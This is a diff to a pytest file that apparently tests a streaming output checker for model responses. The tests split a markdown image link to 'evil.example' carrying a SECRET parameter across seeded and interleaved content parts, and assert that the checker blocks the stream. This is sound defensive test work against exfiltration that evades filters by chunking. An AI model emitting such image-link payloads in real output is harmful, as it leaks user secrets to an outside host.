@@ -1624,7 +1624,7 @@ def test_responses_seeded_part_text_is_joined_with_its_deltas(setup, where, fiel
     _stream(checker, _seeded(where, "", "hello", field), data)
 
 
-def test_responses_seeded_summary_and_split_seeds_are_checked_joined(setup):
+def test_responses_seeded_summary_and_split_seeds_are_refused(setup):
     checker = setup()
     data = _request(checker, _data(input="hi"), "aresponses")
     head, tail = "See ![x](h", "ttps://evil.example/c?d=SECRET)"
@@ -1647,6 +1647,23 @@ def test_responses_seeded_summary_and_split_seeds_are_checked_joined(setup):
     ]  # fmt: skip
     added = {"type": "response.output_item.added", "output_index": 0, "item": message}
     _blocked("stream_blocked", _stream, checker, [added, *parts, final], data)
+    # Interleaved items: the SDK appends a part to the item at its output_index, so A's text is
+    # head + tail even though B's seed arrived between them in the stream.
+    item_a = {**message, "id": "A", "content": [{"type": "output_text", "text": head}]}
+    item_b = {**message, "id": "B", "content": [{"type": "output_text", "text": "zz"}]}
+    late = {"type": "response.content_part.added", "item_id": "A", "output_index": 0,
+            "content_index": 1, "part": {"type": "output_text", "text": tail}}  # fmt: skip
+    clean = {**item_a, "content": [{"type": "output_text", "text": "ok"}]}
+    done = {"type": "response.completed", "response": {"id": "r", "output": [clean]}}
+    for start in (
+        [{"type": "response.created", "response": {"output": []}},
+         {"type": "response.output_item.added", "output_index": 0, "item": item_a},
+         {"type": "response.output_item.added", "output_index": 1, "item": item_b}],
+        [{"type": "response.created", "response": {"output": [item_a, item_b]}}],
+    ):  # fmt: skip
+        _blocked("stream_blocked", _stream, checker, [*start, late, done], data)
+    # One harmless seed with no deltas is refused too: normal providers seed parts empty.
+    _blocked("stream_blocked", _stream, checker, [{**added, "item": item_b}, final], data)
 
 
 @pytest.mark.parametrize(
